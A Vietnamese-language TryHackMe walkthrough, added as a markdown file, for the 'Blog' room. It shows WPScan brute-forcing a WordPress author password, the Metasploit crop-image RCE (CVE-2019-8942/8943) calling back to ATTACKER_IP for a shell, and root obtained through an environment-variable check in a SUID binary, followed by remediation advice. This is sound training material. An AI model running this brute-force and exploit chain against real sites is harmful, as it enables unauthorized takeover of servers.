@@ -1,0 +1,118 @@
+---
+title: 'Blog'
+description: "WPScan brute-force một mật khẩu author yếu, Crop-image RCE của WordPress 5.0 (CVE-2019-8942/8943) cho shell www-data, và một SUID binary tự chế cấp root chỉ cần biến môi trường 'admin' được đặt kết thúc box."
+date: 2026-03-20
+platform: tryhackme
+room: 'Blog'
+roomUrl: 'https://tryhackme.com/room/blog'
+difficulty: medium
+tags:
+  - 'web'
+  - 'wordpress'
+  - 'cve'
+  - 'smb'
+  - 'password-cracking'
+  - 'privesc'
+  - 'linux'
+vulnClasses:
+  - 'authenticated remote code execution'
+  - 'weak credentials'
+  - 'insecure privileged service'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "Blog" trên TryHackMe (Billy Joel's IT Blog). Qua vài rabbit hole cố ý trên một SMB share, WPScan brute-force một mật khẩu author yếu, Crop-image RCE của WordPress 5.0 (CVE-2019-8942/8943) thả một shell www-data, và một SUID binary tự chế trao root ngay khi một biến môi trường_ _`admin`_ _tồn tại._
+
+> Blog là một challenge huấn luyện hợp pháp trên TryHackMe; mọi thao tác ở đây đều thực hiện trên mục tiêu luyện tập được cấp phép. Box này dùng flag dạng giá trị trần; flag và mật khẩu khôi phục được hiển thị dưới dạng `<redacted>` — có thật trên máy, giấu đi ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+WordPress 5.0 trên `blog.thm`, cộng một share **`BillySMB`** ghi được cho mọi người — mà các ảnh/QR/steghide là **rabbit hole** → `wpscan --enumerate u` tìm user `kwheel`/`bjoel`, và một password attack crack được **`kwheel`** (mật khẩu yếu) → WordPress 5.0 dính **Crop-image RCE (CVE-2019-8942/8943)**; Metasploit `wp_crop_rce` với creds của kwheel cho một shell dưới **www-data** → một SUID **`/usr/sbin/checker`** gọi `getenv("admin")` và sinh một root shell nếu biến đó được đặt → `export admin=x; /usr/sbin/checker` → **root** (user flag thật nằm dưới `/media/usb/`, không phải `user.txt` mồi).
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>   # blog.thm
+export ATTACKER_IP=<your-ip>
+```
+
+`nmap` cho thấy SSH, Apache/WordPress 5.0, và Samba:
+
+```text
+22/tcp   open  ssh    OpenSSH 7.6p1 Ubuntu
+80/tcp   open  http   Apache 2.4.29   # WordPress 5.0 — "Billy Joel's IT Blog"
+139/445  open  smb    Samba 4.7.6
+```
+
+Share `BillySMB` (NULL-session) chứa các ảnh với QR code và dữ liệu steghide — tất cả là **rabbit hole** (QR trỏ tới một video YouTube; `rabbit_hole.txt` trích xuất ra nói đúng như vậy). Đường thật là WordPress.
+
+### **Lỗ hổng**
+
+Điểm vào là **Crop-image remote code execution của WordPress 5.0** (CVE-2019-8942/8943): một author đã xác thực có thể lạm dụng post meta và tính năng crop ảnh để ghi một PHP payload vào thư mục theme. Để tới đó chỉ cần một login author hợp lệ, mà một mật khẩu yếu trao cho.
+
+<Callout type="insight">
+
+Privesc là phần đáng nhớ: `/usr/sbin/checker` là SUID root và toàn bộ logic của nó là `if (getenv("admin")) spawn a shell;`. Không mật khẩu, không file — chỉ cần _sự hiện diện_ của biến môi trường `admin`. `ltrace` lộ ra ngay, và `export admin=anything` trước khi chạy nó cho root. Tin một biến môi trường do kẻ tấn công kiểm soát để gác đặc quyền là một bypass xác thực hoàn toàn.
+
+</Callout>
+
+### **Bước 1 — brute một author WordPress, Crop-image RCE → www-data**
+
+```text
+wpscan --url http://blog.thm --enumerate u                 # kwheel, bjoel
+wpscan --url http://blog.thm --usernames kwheel,bjoel --passwords rockyou.txt
+# [SUCCESS] kwheel / <redacted>
+msf > use exploit/multi/http/wp_crop_rce
+msf > set RHOSTS blog.thm; set USERNAME kwheel; set PASSWORD <redacted>; set LHOST $ATTACKER_IP
+msf > run   # -> meterpreter as www-data
+```
+
+`wp-config.php` làm lộ một mật khẩu DB (`wordpressuser` / `<redacted>`), và home của `bjoel` có một `user.txt` mồi (“TRY HARDER”) — không cái nào cần dùng.
+
+### **Bước 2 — bypass env của SUID checker → root**
+
+Một lượt quét SUID tìm một binary không chuẩn; `ltrace` cho thấy kiểm tra tầm thường của nó:
+
+```text
+www-data@blog:/$ find / -perm -4000 2>/dev/null | grep checker   # /usr/sbin/checker
+www-data@blog:/$ ltrace /usr/sbin/checker
+# getenv("admin") = nil ; puts("Not an Admin")
+www-data@blog:/$ export admin=hello
+www-data@blog:/$ /usr/sbin/checker
+root@blog:/# cat /root/root.txt            # <redacted>
+root@blog:/# cat /media/usb/user.txt       # <redacted>  (the real user flag)
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~8.8** (`AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H`). Một mật khẩu author WordPress yếu cộng Crop-image RCE (CVE-2019-8942/8943) cho thực thi mã từ xa đã xác thực dưới www-data. Một SUID binary tự chế trao một root shell chỉ dựa trên một biến môi trường kẻ tấn công đặt được sau đó leo lên root đầy đủ — xâm phạm hoàn toàn host.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Vá WordPress** (Crop-image RCE của 5.0.x được sửa ở 5.0.3+) và ép mật khẩu author mạnh; tắt `xmlrpc.php` nếu không dùng để làm chậm brute force.
+- **Gỡ bỏ SUID binary** **`checker`** — không bao giờ gác root bằng một biến môi trường, và nói chung tránh các SUID helper tự chế. Chương trình SUID phải làm sạch môi trường của nó.
+- **Siết SMB share** — một share đọc/ghi nặc danh là phơi bày không cần thiết dù các file chỉ là mồi.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Không phải dấu vết nào cũng là đường đi.** Các ảnh SMB, QR và steghide là rabbit hole — nhận ra và đi tiếp.
+- **Creds WP yếu + một CVE RCE = shell.** WPScan cộng `wp_crop_rce` là một chuỗi WordPress 5.0 tin cậy.
+- **`ltrace`** **lộ logic SUID tầm thường.** Một binary gác bằng `getenv("admin")` là một root một dòng.
+- **Kiểm tra** **`/media`** **và các mount cho flag thật.** `user.txt` hiển nhiên là mồi.
+
+Blog là một box WordPress-tới-root kinh điển bọc trong vài rabbit hole troll. Cảm ơn đã đọc.
